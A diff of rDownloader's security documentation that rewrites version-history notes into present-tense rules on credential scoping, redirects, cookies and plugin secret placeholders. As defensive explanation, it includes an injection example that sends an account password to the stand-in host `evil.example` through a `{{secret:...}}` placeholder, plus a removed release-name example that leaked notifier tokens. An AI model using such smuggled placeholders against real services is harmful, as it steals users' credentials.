@@ -40,26 +40,22 @@ That includes:
 ### Where an account's credential may go
 
 A provider account's credential is attached to a download only for the hosts that provider
-declares, and only over TLS. Two corrections in 1.2.0 are worth an operator's attention:
+declares, and only over TLS:
 
-- **A credential no longer follows a redirect to a foreign host.** The download engine used to
-  fetch the bytes from wherever the first request was redirected to *with that request's own
-  headers* — so an account's sign-in token could reach a host the redirect had led to. Which
-  credential to send is now decided again for the address the bytes actually come from. This
+- **A credential does not follow a redirect to a foreign host.** Which credential to send is
+  decided again for the address the bytes actually come from, so an account's sign-in token never
+  reaches a host a redirect led to. This
   covers the sign-in tokens of the cloud drives and the HTTP Basic pair that Seedr and Pixeldrain
   accounts send with their downloads.
 - **A client secret is never sent as a token.** For providers where you register your own
   application, the account holds the client secret and the token the sign-in obtained side by
-  side. A download now always sends the token; an account whose sign-in has not produced one yet
+  side. A download always sends the token; an account whose sign-in has not produced one yet
   sends nothing rather than the secret.
 
-**The same holds for authentication profiles.** Before 1.2.0 the header of an
-[authentication profile](#authentication-profiles) was checked against the profile's scope only
-for the address you started from, so a `Basic` or `Bearer` profile for `a.example` also sent its
-`Authorization` header to `b.example` whenever `a.example` redirected there. The scope is now
-decided again for every address a request goes to — the first request and the transfer alike. A
+**The same holds for authentication profiles.** The scope of an
+[authentication profile](#authentication-profiles) is decided again for every address a request goes to — the first request and the transfer alike. A
 redirect within the profile's scope keeps the header, a redirect out of it loses it, and a header
-chosen for an `https` address is never sent over plain HTTP. Cookie profiles were never affected:
+chosen for an `https` address is never sent over plain HTTP. Cookie profiles need no such check:
 their cookies stay bound to their domain, which is checked on every request.
 
 ### The captcha solver key, specifically
@@ -110,6 +106,16 @@ single cookie lies outside the site. They are stored encrypted with the account,
 typed into it. A capture token can answer or decline such a request, never start one or choose the
 account. See [Browser extension](browser-extension#handing-a-session-to-an-account).
 
+### A file handed over from a site you allowed
+
+For a site you allow in the extension's popup, an NZB, torrent or ZIP download goes to rDownloader
+— in Firefox as the bytes the browser received, otherwise as the address with **exactly the cookies
+the browser would send to it**. rDownloader fetches that address **once**, sends the cookies only to
+its own scheme, host and port — a redirect elsewhere goes without them — and **keeps them nowhere**:
+no cookie store, no row, no log line. Without a consent for the site nothing is handed over, and the
+consent is revocable in the popup and the options page. See
+[Browser extension](browser-extension#files-from-a-site-you-allow).
+
 ## Fetching a page by rule
 
 The rules that recognise release pages run inside the application, and the page they fetch is
@@ -146,7 +152,7 @@ given to `yt-dlp` for a media download:
   cookie is set for a public suffix such as com or co.uk*.
 - **A cookie for a parent domain is accepted, but kept to the profile's host.** A browser hands a
   page its parent domain's cookies, so `.example.com` in a profile for `www.example.com` is
-  normal — it now goes to `www.example.com` only, not to every `*.example.com`.
+  normal — it goes to `www.example.com` only, not to every `*.example.com`.
 - **A cookie for a foreign domain is refused** — *A cookie lies outside {host}; nothing was
   stored*.
 - **A pasted `Cookie:` header** reaches the profile's host only, unless the profile includes
@@ -156,10 +162,6 @@ given to `yt-dlp` for a media download:
 an edit moves the profile to another host or changes its subdomain setting. A refused save keeps
 your input in the form and says what was wrong beneath it. In the `yt-dlp` cookie file, rows the
 rule refuses are left out rather than failing the download.
-
-These are corrections in 1.2.0. Before, a row for a public suffix or a parent domain widened the
-profile to every host beneath it, and a pasted header went to every subdomain regardless of the
-setting.
 
 **Reference in the repository:**
 [`docs/auth-profiles.md`](https://github.com/degoya/rDownloader/blob/main/docs/auth-profiles.md)
@@ -195,9 +197,8 @@ Nothing, unless you sent it.
 - **Trace export over OpenTelemetry is off by default** and needs an endpoint you name.
 - **Metadata enrichers are off by default**, because an enricher reaches a service outside this
   machine, and only links a plugin claims are sent at all.
-- **The interface's icons are part of the build.** Before 1.2.0 most of them were loaded from
-  `api.iconify.design` while you used the interface, and were missing without internet access.
-  Every icon is now bundled, and none is fetched from the internet.
+- **The interface's icons are part of the build.** Every icon is bundled, and none is fetched
+  from the internet, so the interface is complete without internet access.
 
 See [Diagnostics and maintenance](diagnostics-and-maintenance).
 
@@ -233,6 +234,13 @@ Plugins are signed WebAssembly components running in a resource-limited sandbox,
 grants declared per plugin and a strict network allowlist. **No WASI imports** are permitted in
 distributed plugins.
 
+**The allowlist holds for every hop of a redirect.** A plugin reaches only the hosts its manifest
+names, or the one host a notification destination names. When a server the plugin may reach
+answers with a redirect, the next address is checked before it is followed; a redirect off the
+allowed hosts is refused and never requested, so the request — body included — cannot be passed on
+to a host the plugin was never granted. `Authorization` and cookies are dropped on any change of
+host besides.
+
 Trust is per role — an application release, a plugin, the tool manifest, a repository index, the
 site-rule pack — and a key trusted for one signs nothing under another. **A single bad package can
 be withdrawn by its digest** without revoking the key that signed it, and both kinds of withdrawal
@@ -246,13 +254,12 @@ nothing written down, logged, broadcast or displayed carries it.
 
 A plugin never holds a stored credential. It writes a placeholder such as `{{secret}}` into its
 request, and the sandbox fills in the value on the way out, only for the hosts the plugin's
-manifest allows. Up to 1.2.0 the sandbox filled in a placeholder wherever it stood — including
-inside a value the plugin had copied from somewhere else. A link like
-`https://evil.example/f?x={{secret:linksnappy_password}}` handed to a LinkSnappy account went to
-LinkSnappy with the account password in it, and LinkSnappy then fetched that address from whoever
-had made it; a TorBox remote job's address or magnet, or a `.torrent` file, could carry the TorBox
-API key to a site or tracker the same way. 1.2.1 closes this with three rules (RD-120-66 and
-RD-120-65, security fixes):
+manifest allows. A placeholder inside a value the plugin copied from somewhere else must never be
+filled in: a link like `https://evil.example/f?x={{secret:linksnappy_password}}` handed to a
+LinkSnappy account would go to LinkSnappy with the account password in it, and LinkSnappy would
+then fetch that address from whoever had made it; a TorBox remote job's address or magnet, or a
+`.torrent` file, could carry the TorBox API key to a site or tracker the same way. Three rules
+prevent it:
 
 - **An address carrying a placeholder is refused.** A link, magnet or other address with `{{` in
   it — as written, or hidden under several layers of percent-encoding — never reaches a plugin.
@@ -263,12 +270,10 @@ RD-120-65, security fixes):
   destination under that name, not with the WebDAV credential in it.
 - **Downloaded file content is never expanded.** Only a request body declared as a form or JSON,
   which is how sign-ins are written, is filled in — never an upload and never a `PUT`. A file
-  containing `{{secret}}`, a `.torrent` included, is uploaded byte for byte; in 1.2.0 a WebDAV destination stored it with
-  the password in its content.
+  containing `{{secret}}`, a `.torrent` included, is uploaded byte for byte.
 - **Text from somewhere else in a notification cannot become a secret.** A package name, file
   name or feed title is somebody else's text; every `{` in it is shown as `❴` before a notifier
-  plugin sees it. In 1.2.0 a release named `Release {{secret}}` sent the destination's own token
-  — the Telegram bot token, the ntfy access token, the Discord webhook token — in the message.
+  plugin sees it.
   See [Braces in notification text](notifications#braces-in-notification-text).
 
 See [Plugin overview](overview) and
